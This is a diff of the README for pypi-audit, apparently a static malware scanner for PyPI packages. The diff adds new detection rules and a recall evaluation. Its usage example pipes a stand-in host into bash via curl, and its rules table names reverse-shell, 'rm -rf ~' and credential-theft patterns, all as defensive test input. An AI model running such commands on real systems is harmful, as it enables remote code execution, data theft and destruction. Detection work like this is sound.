@@ -7,7 +7,7 @@ dependencies, Python 3.9+, MIT.
 python3 pypi_audit.py requests                  # latest sdist + wheel from PyPI
 python3 pypi_audit.py some-pkg==0.3.1
 python3 pypi_audit.py --requirements requirements.txt
-python3 pypi_audit.py ./some-pkg-0.3.1.tar.gz   # or a .whl, a source dir, setup.py, a .pth
+python3 pypi_audit.py ./some-pkg-0.3.1.tar.gz   # or a .whl, an extracted sdist / wheel dir, setup.py, a .pth
 python3 pypi_audit.py --text 'import os; os.system("curl -s https://x.invalid/i.sh | bash")'
 # 🔴 <text>  [CRITICAL]  score=25  (1 findings, 2 info)
 #     CRITICAL Download & Execute  <text>:1  (runs at import)
@@ -55,7 +55,10 @@ Severity depends on **when** the matched code runs. pypi-audit works that out pe
   (`[tool.poetry.build] script`), plus every local module `setup.py` imports or `exec(open(…))`s.
 - **startup:** each `import` line in a `.pth` file, and the module top level of whatever it imports.
 - **import:** module-level statements of package code. The tokenizer separates top-level
-  statements from `def` / `class` bodies and from the `if __name__ == "__main__":` block.
+  statements from `def` / `class` bodies and from the `if __name__ == "__main__":` block. A
+  function that module-level code calls (`def _ping(): …` then `_ping()`) runs at import too,
+  followed up to three calls deep. So does a function `setup.py` imports from a local module and
+  calls.
 - **runtime:** everything else.
 
 **A HIGH finding at install, startup or import time becomes CRITICAL.** The same webhook call
@@ -79,7 +82,14 @@ time runs them.
 | Reverse shell (`os.dup2(sock.fileno(), 0)`, `/dev/tcp/…`, `bash -i >&`) | CRITICAL |
 | Destructive (`shutil.rmtree(Path.home())`, `rm -rf ~`) | CRITICAL |
 | Worm (PyPI upload with a harvested token, TruffleHog) | CRITICAL |
-| `exec` / `eval` of base64 / zlib / marshal / hex / `chr()`-joined / Fernet-decrypted data | HIGH |
+| `exec` / `eval` of base64 / zlib / marshal / hex / `chr()`-joined / Fernet-decrypted data, `eval` fetched by an escaped name, a decoded shell command | HIGH |
+| Python source hidden in base64 / hex / zlib / lzma / bz2 layers (statically peeled and scanned as its own layer) next to an exec / process sink | HIGH |
+| Malware obfuscator kits (Hyperion, BlankOBF, Vare, Kramer banners) | HIGH |
+| Dependency-confusion beacon: host name + user name + a network call in install / import-time code | HIGH |
+| `install` / `develop` command override that makes a network call, runs a `.exe`, or shells out to curl / wget / nc | HIGH |
+| Download and launch: `.pyz` run with `python3`, `os.startfile`, `start`, hidden PowerShell `DownloadFile`, `curl -o f && start f`, `exec()` of a fetched body, `node -e` / `python -c` on a fetched body | HIGH / CRITICAL |
+| PE / ELF bytes written out from a bytes literal | HIGH |
+| Credential store read + network call, both at import / install time; hard-coded Telegram bot token + network | HIGH |
 | Whitespace-hidden code (200+ columns of padding, then `exec` / `__import__`) | HIGH |
 | Browser / Discord / wallet theft (`Login Data`, Discord `leveldb`, `dQw4w9WgXcQ:`, wallet extension IDs, Keychain) | HIGH |
 | Exfiltration hosts (literal Discord / Telegram / Slack webhooks, webhook.site, pipedream, paste sites, ngrok / cloudflared tunnels, OAST / interactsh / Burp collaborator) **+ network** | HIGH |
@@ -118,6 +128,25 @@ that pipe a well-known installer into a shell. They are MEDIUM since a post-free
 
 **Full results: [FINDINGS.md](FINDINGS.md).**
 
+## Recall on real malware
+
+Measured on 1,000 PyPI packages from the
+[DataDog malicious-software-packages dataset](https://github.com/DataDog/malicious-software-packages-dataset)
+(human-triaged, 2022-2026, stratified by year), read statically in memory. Clone waves were
+deduplicated, and the tune and held-out splits share no package and no kit family. Rules were
+frozen before the held-out scan:
+
+| Distinct payloads detected at HIGH+ | Tune (311) | **Held-out (210)** |
+| --- | --- | --- |
+| v0.1.0 rules | 46.6% | 54.1% |
+| v0.2.0 (frozen) | 86.5% | **75.7%** |
+
+The dataset was mostly found *by* GuardDog, so it is biased toward GuardDog-style shapes. What
+pypi-audit still misses: install-time actions no rule models (git-cloning a stealer into the
+Startup folder), payloads in runtime functions of typosquatted library clones, cross-file
+download-then-run (the compromised ultralytics release), and stubs whose payload is a malicious
+dependency. **Method, miss classes and the precision re-check: [RECALL.md](RECALL.md).**
+
 ## How it differs from GuardDog
 
 [DataDog/guarddog](https://github.com/DataDog/guarddog) is the established open-source tool in
@@ -135,6 +164,8 @@ pypi-audit makes different trade-offs:
   Writing a `.pth` into site-packages is its own rule.
 - **A measured, held-out false-positive rate** on the most-downloaded packages, reported with
   rules frozen before the held-out scan (see FINDINGS.md).
+- **A measured, held-out recall** on real malware (DataDog dataset, family-disjoint split,
+  rules frozen before the held-out scan, see RECALL.md).
 - **No metadata heuristics.** pypi-audit doesn't score typosquat names, maintainer changes or
   release age. Pair it with something that does.
 
@@ -173,7 +204,9 @@ This is static, pattern-based analysis. A determined attacker can split a payloa
 fetch stage two at runtime from an innocuous host, or use a fresh collector. A SAFE result means
 "no known-bad shape", not proof. Treat findings as leads for human review, not verdicts.
 Compiled extensions (`.so` / `.pyd`) and native build files (`CMakeLists.txt`, `meson.build`)
-are not analysed. Files over 1.5 MB are skipped as generated. When a wheel exists, an sdist
+are not analysed. Files over 1.5 MB are skipped as generated, except `setup.py`, which is read
+clipped to its first and last 750 KB. Base64 / hex layers are decoded, but custom ciphers (XOR
+keystreams, `compile()` of a computed string) are not. Data flow is tracked within a file only. When a wheel exists, an sdist
 over 8 MB is skipped, because pip installs the wheel. There are no typosquat or metadata checks.
 
 ## Related
